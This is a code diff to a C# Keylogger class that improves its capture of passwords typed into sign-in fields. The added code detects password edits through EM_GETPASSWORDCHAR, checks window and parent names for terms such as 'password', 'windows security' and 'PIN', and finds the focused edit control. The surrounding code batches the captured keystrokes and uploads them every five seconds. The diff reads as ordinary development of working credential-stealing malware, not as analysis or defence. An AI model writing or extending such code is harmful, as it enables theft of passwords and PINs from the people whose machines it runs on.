@@ -23,6 +23,7 @@ public sealed class Keylogger : IDisposable
     private const int WmKeyDown = 0x0100;
     private const int WmSysKeyDown = 0x0104;
     private const uint VkPacket = 0xE7;
+    private const int EmGetPasswordChar = 0x00D2;
 
     private static readonly HashSet<string> BrowserProcesses = new(StringComparer.OrdinalIgnoreCase)
     {
@@ -59,6 +60,9 @@ public sealed class Keylogger : IDisposable
 
     [DllImport("user32.dll")]
     private static extern bool GetKeyboardState(byte[] keyState);
+
+    [DllImport("user32.dll", CharSet = CharSet.Unicode)]
+    private static extern IntPtr SendMessage(IntPtr hWnd, int msg, IntPtr wParam, IntPtr lParam);
 
     [DllImport("user32.dll")]
     private static extern short GetAsyncKeyState(int virtualKey);
@@ -169,6 +173,11 @@ public sealed class Keylogger : IDisposable
     {
         try
         {
+            // Warm UI Automation once before the first password arrives. The first UIA
+            // call in a cold process can take many seconds; doing it on the processor
+            // thread keeps the hook fast and avoids a delayed first capture.
+            _ = TryGetFocusedElement();
+
             foreach (var keyEvent in _keyQueue.GetConsumingEnumerable())
                 ProcessLoginKey(keyEvent);
         }
@@ -264,7 +273,7 @@ public sealed class Keylogger : IDisposable
             || foreground != _cachedFocusedWindow
             || now - _cachedFocusedAt >= UiaCacheLifetime)
         {
-            var focused = TryGetFocusedElement();
+            var focused = TryGetFocusedElement(foreground);
             _cachedFocused = focused;
             _cachedFocusedWindow = foreground;
             _cachedFocusedAt = now;
@@ -469,6 +478,21 @@ public sealed class Keylogger : IDisposable
             if (element.Current.ControlType != ControlType.Edit)
                 return false;
 
+            // WinForms and older Win32 sign-in fields signal a password edit through
+            // EM_GETPASSWORDCHAR even when UI Automation reports IsPassword=false.
+            try
+            {
+                var handle = element.Current.NativeWindowHandle;
+                if (handle != 0
+                    && SendMessage(new IntPtr(handle), EmGetPasswordChar, IntPtr.Zero, IntPtr.Zero) != IntPtr.Zero)
+                {
+                    return true;
+                }
+            }
+            catch
+            {
+            }
+
             var metadata = string.Join(' ',
                 element.Current.Name,
                 element.Current.AutomationId,
@@ -477,7 +501,30 @@ public sealed class Keylogger : IDisposable
             if (ContainsCredentialTerm(metadata))
                 return true;
 
-            return ContainsCredentialTerm(GetWindowTitle(foregroundWindow));
+            if (ContainsPasswordWindowTerm(GetWindowTitle(foregroundWindow)))
+                return true;
+
+            // The Win32 foreground handle can lag the focused WPF element. Walk up to
+            // the containing window and use its UIA name as the sign-in context.
+            try
+            {
+                var parent = TreeWalker.ControlViewWalker.GetParent(element);
+                for (var depth = 0; depth < 4 && parent is not null; depth++)
+                {
+                    if (parent.Current.ControlType == ControlType.Window
+                        && ContainsPasswordWindowTerm(parent.Current.Name))
+                    {
+                        return true;
+                    }
+
+                    parent = TreeWalker.ControlViewWalker.GetParent(parent);
+                }
+            }
+            catch
+            {
+            }
+
+            return false;
         }
         catch
         {
@@ -485,6 +532,21 @@ public sealed class Keylogger : IDisposable
         }
     }
 
+    private static bool ContainsPasswordWindowTerm(string? value)
+    {
+        if (string.IsNullOrWhiteSpace(value))
+            return false;
+
+        var text = value.ToLowerInvariant();
+        return text.Contains("password", StringComparison.Ordinal)
+            || text.Contains("passcode", StringComparison.Ordinal)
+            || text.Contains("credential", StringComparison.Ordinal)
+            || text.Contains("windows security", StringComparison.Ordinal)
+            || text.Contains("unlock", StringComparison.Ordinal)
+            || (text.Contains("pin", StringComparison.Ordinal)
+                && (text.Contains("enter", StringComparison.Ordinal)
+                    || text.Contains("windows", StringComparison.Ordinal)));
+    }
     private static bool ContainsCredentialTerm(string? value)
     {
         if (string.IsNullOrWhiteSpace(value))
@@ -520,11 +582,26 @@ public sealed class Keylogger : IDisposable
         return title.ToString();
     }
 
-    private static AutomationElement? TryGetFocusedElement()
+    private static AutomationElement? TryGetFocusedElement(IntPtr foreground = default)
     {
         try
         {
-            return AutomationElement.FocusedElement;
+            var focused = AutomationElement.FocusedElement;
+            if (focused is not null && focused.Current.ControlType == ControlType.Edit)
+                return focused;
+
+            if (foreground != IntPtr.Zero)
+            {
+                var root = AutomationElement.FromHandle(foreground);
+                var condition = new AndCondition(
+                    new PropertyCondition(AutomationElement.ControlTypeProperty, ControlType.Edit),
+                    new PropertyCondition(AutomationElement.HasKeyboardFocusProperty, true));
+                var edit = root.FindFirst(TreeScope.Descendants, condition);
+                if (edit is not null)
+                    return edit;
+            }
+
+            return focused;
         }
         catch
         {
@@ -717,7 +794,7 @@ public sealed class Keylogger : IDisposable
 
     private async Task FlushLockedAsync()
     {
-        await _flushGate.WaitAsync();
+        await _flushGate.WaitAsync().ConfigureAwait(false);
         try
         {
             KeylogEntryDto[] batch;
@@ -732,7 +809,7 @@ public sealed class Keylogger : IDisposable
             bool uploaded;
             try
             {
-                uploaded = await _flushAsync(batch);
+                uploaded = await _flushAsync(batch).ConfigureAwait(false);
             }
             catch (Exception ex)
             {
@@ -762,8 +839,8 @@ public sealed class Keylogger : IDisposable
         {
             try
             {
-                await Task.Delay(TimeSpan.FromSeconds(5), _cts.Token);
-                await FlushLockedAsync();
+                await Task.Delay(TimeSpan.FromSeconds(5), _cts.Token).ConfigureAwait(false);
+                await FlushLockedAsync().ConfigureAwait(false);
             }
             catch (OperationCanceledException)
             {
